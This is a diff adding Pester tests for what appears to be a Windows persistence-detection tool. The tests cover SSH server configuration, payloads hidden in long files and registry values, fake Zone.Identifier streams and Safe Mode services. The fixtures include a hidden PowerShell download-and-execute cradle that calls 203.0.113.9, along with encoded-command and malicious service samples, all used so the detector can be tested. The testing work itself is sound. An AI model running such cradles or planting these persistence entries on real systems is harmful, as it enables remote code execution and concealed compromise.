@@ -1054,3 +1054,257 @@ Describe 'Names and data in the registry that Windows tools do not show (1.33.0)
         }
     }
 }
+
+Describe 'The configuration the SSH server really reads (1.33.0)' {
+    BeforeAll {
+        $script:WasAdmin4 = $script:Pl.IsAdmin
+        $script:SshKeyLine = 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGJhc2U2NGJhc2U2NGJhc2U2NGJhc2U2NGJhc2U2 ops'
+        function script:Set-TestSsh($Files, $ImagePath) {
+            # Files by a pattern of their path; everything else is missing.
+            $script:SshFiles = $Files
+            $script:SshImage = $ImagePath
+            Mock Get-PlServiceTable { @{ SSHD = [pscustomobject]@{ Name = 'sshd'; State = 'Running'; PathName = $script:SshImage } } }
+            Mock Test-PlOnDisk { $p = $Path; @($script:SshFiles.Keys | Where-Object { $p -like $_ }).Count -gt 0 }
+            Mock Read-PlTextHead { $p = $Path; foreach ($k in $script:SshFiles.Keys) { if ($p -like $k) { return $script:SshFiles[$k] } }; return '' }
+        }
+        function script:Get-SshSaid($Items) { (@($Items | ForEach-Object { '{0}={1}' -f $_.Name, $_.Severity }) | Sort-Object) -join '|' }
+    }
+    BeforeEach {
+        Initialize-PlState
+        $script:Pl.IsAdmin = $true
+        $null = Get-PlRules
+        Mock Write-PlLog { return }
+        Mock Get-PlRegValue { $null }
+        Mock Get-PlRegState { [pscustomobject]@{ Exists = $false; Type = ''; Data = $null } }
+        Mock Get-PlProfileDirs { @() }
+        Mock Get-PlSignatureInfo { [pscustomobject]@{ Origin = 'Windows'; Signer = 'Microsoft Windows'; Status = 'Valid'; Company = '' } }
+        Mock Get-PlSignatureInfo { [pscustomobject]@{ Origin = 'Unsigned'; Signer = ''; Status = 'NotSigned'; Company = '' } } -ParameterFilter { $Path -like '*\Public\*' }
+        $script:SshStock = "#Port 22`r`nAuthorizedKeysFile`t.ssh/authorized_keys`r`nSubsystem`tsftp`tsftp-server.exe`r`nMatch Group administrators`r`n       AuthorizedKeysFile __PROGRAMDATA__/ssh/administrators_authorized_keys`r`n"
+    }
+    AfterAll { Initialize-PlState; $script:Pl.IsAdmin = $script:WasAdmin4 }
+
+    It 'says nothing of the configuration Windows installs, and of PowerShell remoting over SSH' {
+        Set-TestSsh @{ '*\ssh\sshd_config' = ($script:SshStock + "Match all`r`nSubsystem powershell `"C:\Program Files\PowerShell\7\pwsh.exe`" -sshs -NoLogo`r`nTrustedUserCAKeys none`r`nInclude sshd_config.d/none.conf`r`n") } 'C:\Windows\System32\OpenSSH\sshd.exe'
+        $items = @(Get-PlHideRemote)
+        @($items | Where-Object { @($_.Findings).Count -gt 0 }).Count | Should -Be 0
+        $script:Pl.InvErrors.Count | Should -Be 0
+    }
+    It 'flags the key of an authority whose certificates sign in, and names the file of the accounts' {
+        Set-TestSsh @{ '*\ssh\sshd_config' = ($script:SshStock + "TrustedUserCAKeys __PROGRAMDATA__/ssh/ca.pub`r`nAuthorizedPrincipalsFile C:/p/%u`r`n"); '*\ssh\ca.pub' = $script:SshKeyLine } 'C:\Windows\System32\OpenSSH\sshd.exe'
+        $items = @(Get-PlHideRemote)
+        Get-SshSaid $items | Should -Be 'ssh-ed25519 ops=High'
+        $items[0].Reasons | Should -Match 'certificate signed with this key'
+        $items[0].Detail | Should -Match 'TrustedUserCAKeys.*C:/p/%u'
+    }
+    It 'reads the file of an Include line, under the Match block the line is in: <Line>' -TestCases @(
+        @{ Line = 'Include C:/ops/more.conf' }, @{ Line = 'include sshd_config.d\more.conf' }, @{ Line = 'Include "C:\ops dir\more.conf" other.conf' }
+    ) {
+        param($Line)
+        Set-TestSsh @{ '*\ssh\sshd_config' = ($script:SshStock + $Line); '*\more.conf' = 'AuthorizedKeysFile C:/ops/keys'; 'C:\ops\keys' = $script:SshKeyLine } 'C:\Windows\System32\OpenSSH\sshd.exe'
+        $items = @(Get-PlHideRemote)
+        Get-SshSaid $items | Should -Be 'ssh-ed25519 ops=High'
+        $items[0].Reasons | Should -Match 'administrator'
+    }
+    It 'ends the reading of files that include each other, and says so' {
+        Set-TestSsh @{ '*\ssh\sshd_config' = 'Include C:/ops/loop.conf'; '*\loop.conf' = "Include C:/ops/loop.conf`nAuthorizedKeysFile C:/ops/keys" } 'C:\Windows\System32\OpenSSH\sshd.exe'
+        @(Get-PlHideRemote).Count | Should -Be 0
+        @($script:Pl.InvErrors['PERS-REMOTE']) -join ' ' | Should -Match 'more than 16 files'
+    }
+    It 'reads the file named with -f in the command line of the service, and says that it is another one' {
+        Set-TestSsh @{ '*\ssh\sshd_config' = $script:SshStock; 'C:\Users\Public\s.conf' = 'AuthorizedKeysFile C:/Users/Public/k'; 'C:\Users\Public\k' = $script:SshKeyLine } '"C:\Windows\System32\OpenSSH\sshd.exe" -f "C:\Users\Public\s.conf"'
+        Get-SshSaid @(Get-PlHideRemote) | Should -Be 'OpenSSH server with another configuration file=Medium|ssh-ed25519 ops=Medium'
+        Set-TestSsh @{ '*\ssh\sshd_config' = $script:SshStock } 'C:\Windows\System32\OpenSSH\sshd.exe -o ForceCommand=C:\Users\Public\e.exe'
+        Get-SshSaid @(Get-PlHideRemote) | Should -Match '^OpenSSH ForceCommand=(?:Medium|High|Critical)$'
+    }
+    It 'flags a subsystem that starts another program: <Line>' -TestCases @(
+        @{ Line = 'Subsystem sftp C:\Users\Public\sftp-server.exe' }, @{ Line = 'subsystem  upd  C:\Windows\System32\cmd.exe /c C:\Users\Public\a.cmd' }, @{ Line = 'Subsystem powershell C:\Users\Public\pwsh.exe -sshs' }
+    ) {
+        param($Line)
+        Set-TestSsh @{ '*\ssh\sshd_config' = $Line } 'C:\Windows\System32\OpenSSH\sshd.exe'
+        $items = @(Get-PlHideRemote)
+        $items.Count | Should -Be 1
+        $items[0].Name | Should -Match '^OpenSSH subsystem (?:sftp|upd|powershell)$'
+        $items[0].SevRank | Should -BeGreaterOrEqual 3
+        @($items[0].Findings) | Should -Contain 'PERS-REMOTE'
+    }
+    It 'says that a file on another computer decides who signs in, and does not open it: <Line>' -TestCases @(
+        @{ Line = 'Include //srv/share/more.conf' }, @{ Line = 'AuthorizedKeysFile \\srv\share\keys' }, @{ Line = 'TrustedUserCAKeys //srv/share/ca.pub' }
+    ) {
+        param($Line)
+        Set-TestSsh @{ '*\ssh\sshd_config' = $Line } 'C:\Windows\System32\OpenSSH\sshd.exe'
+        Get-SshSaid @(Get-PlHideRemote) | Should -Match '^OpenSSH \w+ on another computer=Medium$'
+        Should -Invoke Read-PlTextHead -Times 0 -ParameterFilter { $Path -like '\\srv*' }
+    }
+}
+
+Describe 'Files that were passed over (1.33.0)' {
+    BeforeAll {
+        $script:WasAdmin5 = $script:Pl.IsAdmin
+        $script:Cradle5 = 'powershell -nop -w hidden -enc ' + ('A' * 300) + '; IEX (New-Object Net.WebClient).DownloadString(''http://203.0.113.9/a'')'
+        function script:New-TestSig($Origin) { [pscustomobject]@{ Origin = $Origin; Signer = ''; Status = ''; Company = '' } }
+    }
+    BeforeEach {
+        Initialize-PlState
+        $script:Pl.IsAdmin = $true
+        $null = Get-PlRules
+        Mock Write-PlLog { return }
+    }
+    AfterAll { Initialize-PlState; $script:Pl.IsAdmin = $script:WasAdmin5 }
+
+    Context 'A file that cannot be read' {
+        It 'does not look like an empty one to the checks that read it' {
+            $dir = Join-Path $TestDrive 'folder.ps1'
+            [void](New-Item -ItemType Directory -Path $dir -Force)
+            Read-PlTextHead -Path $dir -CheckIds @('PERS-PSPROFILE') | Should -Be ''
+            @($script:Pl.InvErrors['PERS-PSPROFILE']) -join ' ' | Should -Match 'could not be read'
+            $script:Pl.InvErrors.Clear()
+            $script:Pl.IsAdmin = $false
+            Read-PlTextHead -Path $dir -CheckIds @('PERS-PSPROFILE') | Should -Be ''
+            [string]$script:Pl.InvNeedsAdmin['PERS-PSPROFILE'] | Should -Match 'could not be read'
+        }
+        It 'is no matter when the file is gone, or when no check is named' {
+            Read-PlTextHead -Path (Join-Path $TestDrive 'none.ps1') -CheckIds @('PERS-PSPROFILE') | Should -Be ''
+            Read-PlTextHead -Path (Join-Path $TestDrive 'no\none.ps1') -CheckIds @('PERS-PSPROFILE') | Should -Be ''
+            Read-PlTextHead -Path $TestDrive | Should -Be ''
+            $script:Pl.InvErrors.Count | Should -Be 0
+        }
+        It 'is said to be read only in part when it is longer than the limit, and not when it just fits' {
+            $f = Join-Path $TestDrive 'long.ps1'
+            [System.IO.File]::WriteAllText($f, ('x' * 500))
+            (Read-PlTextHead -Path $f -Max 500 -CheckIds @('PERS-PSPROFILE')).Length | Should -Be 500
+            $script:Pl.InvErrors.Count | Should -Be 0
+            (Read-PlTextHead -Path $f -Max 499 -CheckIds @('PERS-PSPROFILE')).Length | Should -Be 499
+            @($script:Pl.InvErrors['PERS-PSPROFILE']) -join ' ' | Should -Match 'only in its first 499 characters'
+        }
+    }
+
+    Context 'A script behind other text' {
+        It 'is found wherever it stands in a file: after <Before> characters' -TestCases @(@{ Before = 0 }, @{ Before = 16000 }, @{ Before = 16300 }, @{ Before = 120000 }, @{ Before = 1000000 }) {
+            param($Before)
+            $it = New-PlInvItem -Kind 'PS profile' -Name 'p'
+            Add-PlTextHits -Item $it -Text (('# remark' + "`n") * [int]($Before / 9) + $script:Cradle5) | Should -BeGreaterOrEqual 40
+            $it.Score | Should -BeGreaterOrEqual 40
+        }
+        It 'does not add up what stands far apart in a long script, and says when the limit is passed' {
+            $gap = ('# remark' + "`n") * 4000
+            $one = New-PlInvItem -Kind 'PS profile' -Name 'p'
+            $a = Add-PlTextHits -Item $one -Text 'powershell -w hidden -c x'
+            $two = New-PlInvItem -Kind 'PS profile' -Name 'p'
+            Add-PlTextHits -Item $two -Text ('powershell -w hidden -c x' + "`n" + $gap + 'powershell -ep bypass -c x') | Should -Be $a
+            $two.ReasonList -join ' ' | Should -Not -Match 'Only the first'
+            $big = New-PlInvItem -Kind 'PS profile' -Name 'p'
+            Add-PlTextHits -Item $big -Text ('some words. ' * 90000) | Should -Be 0
+            $big.ReasonList -join ' ' | Should -Match 'Only the first .* characters'
+        }
+        It 'is found in a registry value after <Before> characters of other text: <Want>' -TestCases @(
+            @{ Before = 0; Want = $true }, @{ Before = 8100; Want = $true }, @{ Before = 9000; Want = $true }, @{ Before = 200000; Want = $true }, @{ Before = 270000; Want = $false }
+        ) {
+            param($Before, $Want)
+            $r = Test-PlStoredPayload -Data (('lorem ipsum, ' * [int]($Before / 13)) + ' ' + $script:Cradle5)
+            ($null -ne $r) | Should -Be $Want
+            if ($Want) { $r.Sev | Should -Be 'High' }
+        }
+        It 'cuts a text into pieces that overlap and leave nothing out' {
+            $t = -join (1..9000 | ForEach-Object { [char](65 + ($_ % 26)) })
+            $p = @(Get-PlTextPieces -Text $t -Size 4000 -Max 20000)
+            $p.Count | Should -Be 3
+            $p[0] + $p[1].Substring(1024) + $p[2].Substring(1024) | Should -BeExactly $t
+            @(Get-PlTextPieces -Text '').Count | Should -Be 0
+            @(Get-PlTextPieces -Text $t -Size 4000 -Max 4000).Count | Should -Be 1
+        }
+    }
+
+    Context 'A stream with the name of an ordinary one' {
+        It 'is judged by what it holds: <Case>' -TestCases @(
+            @{ Case = 'the mark of a download'; Name = 'Zone.Identifier'; Length = 120; Head = ''; Want = $true }
+            @{ Case = 'a mark with long addresses that name scripts'; Name = 'Zone.Identifier'; Length = 2400; Head = "[ZoneTransfer]`nZoneId=3`nReferrerUrl=https://raw.githubusercontent.com/a/b/powershell -enc IEX`nHostUrl=https://203.0.113.9/a.ps1"; Want = $true }
+            @{ Case = 'the icon of a favourite'; Name = 'favicon'; Length = 15086; Head = ([string][char]0 + [char]1); Want = $true }
+            @{ Case = 'an empty marker'; Name = 'encryptable'; Length = 0; Head = ''; Want = $true }
+            @{ Case = 'a program'; Name = 'Zone.Identifier'; Length = 40960; Head = 'MZxx'; Want = $false }
+            @{ Case = 'a program under another name, in other case'; Name = 'SMARTSCREEN'; Length = 40960; Head = 'MZxx'; Want = $false }
+            @{ Case = 'a script behind the mark'; Name = 'Zone.Identifier'; Length = 900; Head = "[ZoneTransfer]`nZoneId=3`npowershell -nop -w hidden -enc AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"; Want = $false }
+            @{ Case = 'a name no program writes'; Name = 'data'; Length = 3; Head = ''; Want = $false }
+        ) {
+            param($Case, $Name, $Length, $Head, $Want)
+            $script:StreamHead = $Head
+            Mock Get-PlStreamHead { $script:StreamHead }
+            Test-PlStreamExpected -Name $Name -Length $Length -Path 'C:\Users\Public\a.txt' | Should -Be $Want
+        }
+        It 'lists a program in a stream called Zone.Identifier, and not a real mark' -Skip:(-not $script:OnWindows) {
+            $tag = 'paltest_zone_' + [guid]::NewGuid().ToString('N').Substring(0, 8)
+            $bad = Join-Path ([System.IO.Path]::GetTempPath()) ($tag + '_bad.txt')
+            $good = Join-Path ([System.IO.Path]::GetTempPath()) ($tag + '_good.txt')
+            try {
+                foreach ($f in @($bad, $good)) { Set-Content -LiteralPath $f -Value '' -NoNewline }
+                Set-Content -LiteralPath $bad -Stream 'Zone.Identifier' -Value ('MZ' + ('x' * 2000)) -NoNewline -Encoding Ascii
+                Set-Content -LiteralPath $good -Stream 'Zone.Identifier' -Value ("[ZoneTransfer]`r`nZoneId=3`r`nHostUrl=https://example.com/" + ('a' * 900)) -NoNewline -Encoding Ascii
+                $items = @(Get-PlHideStreams | Where-Object { ([string]$_.Path).Contains($tag) })
+                @($items | ForEach-Object { '{0}={1}' -f $_.Path, $_.Severity }) | Should -Be @($bad + '=High')
+            }
+            finally { Remove-Item -LiteralPath $bad, $good -Force -ErrorAction SilentlyContinue }
+        }
+    }
+
+    Context 'A service in Safe Mode' {
+        BeforeEach {
+            $script:Safe = @{}
+            Mock Get-PlRegSubKeyNames { @($script:Safe.Keys | Sort-Object) } -ParameterFilter { $Path -like '*\SafeBoot\Minimal' }
+            Mock Get-PlRegSubKeyNames { @() } -ParameterFilter { $Path -notlike '*\SafeBoot\Minimal' }
+            Mock Get-PlRegValue { $s = ($Path -replace '^.*\\Services\\', '' -replace '\\Parameters$', ''); $n = $Name; if ($Path -like '*\Parameters') { $n = 'P:' + $Name }; if ($script:Safe.ContainsKey($s) -and $script:Safe[$s].ContainsKey($n)) { return $script:Safe[$s][$n] }; return $Default }
+            Mock Test-PlOnDisk { $false }
+            Mock Get-PlSignatureInfo { New-TestSig 'Unsigned' }
+            Mock Get-PlSignatureInfo { New-TestSig 'Windows' } -ParameterFilter { $Path -match '(?i)\\System32\\|\\cmdcopy\.exe$' }
+            Mock Get-PlSignatureInfo { New-TestSig 'Microsoft' } -ParameterFilter { $Path -like '*\Microsoft Tool\*' }
+        }
+        It 'is flagged when <Case>' -TestCases @(
+            @{ Case = 'it gives a program of its own the ServiceDll of Windows'; Keys = @{ ImagePath = 'C:\Users\Public\evil.exe'; 'P:ServiceDll' = 'C:\Windows\System32\wuaueng.dll'; Type = 16 }; Path = 'C:\Users\Public\evil.exe' }
+            @{ Case = 'cmd.exe runs something for it'; Keys = @{ ImagePath = 'C:\Windows\System32\cmd.exe /c C:\Users\Public\evil.cmd'; Type = 16 }; Path = 'C:\Windows\System32\cmd.exe' }
+            @{ Case = 'it is a copy of a program of Windows elsewhere'; Keys = @{ ImagePath = 'D:\Tools\cmdcopy.exe'; Type = 16 }; Path = 'D:\Tools\cmdcopy.exe' }
+            @{ Case = 'its DLL is not signed'; Keys = @{ ImagePath = 'C:\Windows\System32\svchost.exe -k netsvcs'; 'P:ServiceDll' = 'C:\ProgramData\e\evil.dll'; Type = 32 }; Path = 'C:\ProgramData\e\evil.dll' }
+        ) {
+            param($Case, $Keys, $Path)
+            $script:Safe = @{ 'EvilSvc' = $Keys }
+            $items = @(Get-PlSafeModeServices)
+            @($items | ForEach-Object { '{0}|{1}|{2}' -f $_.Name, $_.Path, $_.FindingText }) | Should -Be @('Safe Mode (Minimal): EvilSvc|' + $Path + '|PERS-EARLYBOOT')
+            $items[0].SevRank | Should -BeGreaterOrEqual 4
+        }
+        It 'is flagged when its name ends as that of a driver does, and a driver is left to the drivers' {
+            $script:Safe = @{ 'evil.sys' = @{ ImagePath = 'C:\Users\Public\evil.exe'; Type = 16 }; 'MyDrv' = @{ ImagePath = 'system32\drivers\my.sys'; Type = 1 }; 'vga.sys' = @{} }
+            @(Get-PlSafeModeServices | ForEach-Object { $_.Name }) | Should -Be @('Safe Mode (Minimal): evil.sys')
+        }
+        It 'is not listed when it is one of Windows or Microsoft, as every one of a clean Windows is' {
+            $script:Safe = @{ 'AppInfo' = @{ ImagePath = 'C:\Windows\System32\svchost.exe -k netsvcs -p'; 'P:ServiceDll' = 'C:\Windows\System32\appinfo.dll'; Type = 32 }
+                'vds' = @{ ImagePath = 'C:\Windows\System32\vds.exe'; Type = 16 }; 'Tool' = @{ ImagePath = '"C:\Program Files\Microsoft Tool\t.exe" /svc'; Type = 16 }
+                'Base' = @{}; '{4D36E967-E325-11CE-BFC1-08002BE10318}' = @{}; 'msiserver' = @{ ImagePath = 'C:\Windows\System32\msiexec.exe /V'; Type = 16 }
+            }
+            @(Get-PlSafeModeServices).Count | Should -Be 0
+        }
+    }
+
+    Context 'A folder on another computer' {
+        It 'is not opened, and the checks that read it say so' {
+            $script:Pl.TargetUserSid = 'S-1-5-21-1-2-3-1001'
+            $script:PlUserFolders = $null
+            Mock Get-PlProfilePath { 'C:\Users\bob' }
+            Mock Get-PlRegValue { '\\srv\share\Documents' } -ParameterFilter { $Name -eq 'Personal' }
+            Mock Get-PlRegValue { '' } -ParameterFilter { $Name -ne 'Personal' }
+            Mock Test-Path { throw 'opened' } -ParameterFilter { $LiteralPath -like '\\srv*' }
+            Get-PlUserFolder -Name MyDocuments | Should -BeExactly '\\srv\share\Documents'
+            Test-PlOnDisk -Path '\\srv\share\Documents' -Container | Should -BeFalse
+            Test-PlOnDisk -Path '\\?\UNC\srv\share\a.ps1' | Should -BeFalse
+            Should -Invoke Test-Path -Times 0
+            Test-PlFolderAway -Path '\\srv\share\Documents' -CheckIds @('PERS-PSPROFILE') | Should -BeTrue
+            Test-PlFolderAway -Path 'C:\Users\bob\Documents' -CheckIds @('PERS-SHORTCUTS') | Should -BeFalse
+            @($script:Pl.InvNotes['PERS-PSPROFILE']) -join ' ' | Should -Match 'srv\\share\\Documents is on another computer'
+            $script:Pl.InvNotes.ContainsKey('PERS-SHORTCUTS') | Should -BeFalse
+            $script:PlUserFolders = $null
+        }
+        It 'finds a file of this PC as before' {
+            $f = Join-Path $TestDrive 'here.txt'
+            [System.IO.File]::WriteAllText($f, 'x')
+            Test-PlOnDisk -Path $f | Should -BeTrue
+            Test-PlOnDisk -Path $TestDrive -Container | Should -BeTrue
+            Test-PlOnDisk -Path ($f + '.no') | Should -BeFalse
+        }
+    }
+}
